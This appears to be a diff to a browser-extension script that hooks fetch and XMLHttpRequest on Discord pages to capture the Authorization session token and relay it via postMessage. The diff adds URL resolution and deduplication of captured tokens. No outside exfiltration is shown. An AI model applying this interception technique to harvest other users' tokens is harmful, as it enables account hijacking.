@@ -21,12 +21,34 @@
   const MARKER = '__adHook';
   const SEND_RE = /\/api\/v\d+\/channels\/[^/]+\/messages(?:\?|$)/i;
   const DISCORD_RE = /^https?:\/\/(?:[a-z0-9-]+\.)?discord(?:app)?\.com\//i;
-  const isDiscordUrl = (url) => DISCORD_RE.test(String(url ?? ''));
+
+  const resolveUrl = (raw) => {
+    const s = String(raw ?? '');
+    if (/^[a-z][a-z0-9+.-]*:/i.test(s)) return s;
+    if (s.startsWith('//')) return (window.location?.protocol ?? 'https:') + s;
+    try {
+      if (typeof URL === 'function') {
+        return new URL(s, document?.baseURI ?? window.location?.href ?? 'https://discord.com/').href;
+      }
+    } catch {}
+    const origin = window.location?.origin;
+    if (origin && s.startsWith('/')) return origin + s;
+    return s;
+  };
+  const isDiscordUrl = (url) => DISCORD_RE.test(resolveUrl(url));
 
   const post = (kind, payload) => {
     try {
       window.postMessage({ [MARKER]: nonce, kind, ...payload }, window.location.origin);
     } catch {}
+  };
+
+  let lastToken = null;
+  const postToken = (raw) => {
+    if (typeof raw !== 'string' || !raw) return;
+    if (raw === lastToken) return;
+    lastToken = raw;
+    post('token', { token: raw });
   };
 
   const readAuth = (headers) => {
@@ -45,13 +67,14 @@
   const origFetch = window.fetch;
   if (typeof origFetch === 'function') {
     window.fetch = function (input, init) {
-      const url = typeof input === 'string' ? input : (input?.url ?? '');
+      const rawUrl = typeof input === 'string' ? input : (input?.url ?? '');
+      const url = resolveUrl(rawUrl);
       const method = String(init?.method ?? (isRequest(input) ? input.method : 'GET')).toUpperCase();
       try {
         // only Discord's own requests carry the session token we care about
         if (isDiscordUrl(url)) {
           const auth = readAuth(init?.headers) ?? (isRequest(input) ? readAuth(input.headers) : null);
-          if (auth) post('token', { token: auth });
+          postToken(auth);
         }
       } catch {}
       const promise = origFetch.apply(this, arguments);
@@ -71,13 +94,13 @@
 
   XMLHttpRequest.prototype.open = function (method, url) {
     this.__adM = String(method).toUpperCase();
-    this.__adU = String(url ?? '');
+    this.__adU = resolveUrl(url);
     return xhrOpen.apply(this, arguments);
   };
 
   XMLHttpRequest.prototype.setRequestHeader = function (name, value) {
     try {
-      if (isDiscordUrl(this.__adU) && /^authorization$/i.test(String(name))) post('token', { token: String(value) });
+      if (isDiscordUrl(this.__adU) && /^authorization$/i.test(String(name))) postToken(String(value));
     } catch {}
     return xhrSet.apply(this, arguments);
   };
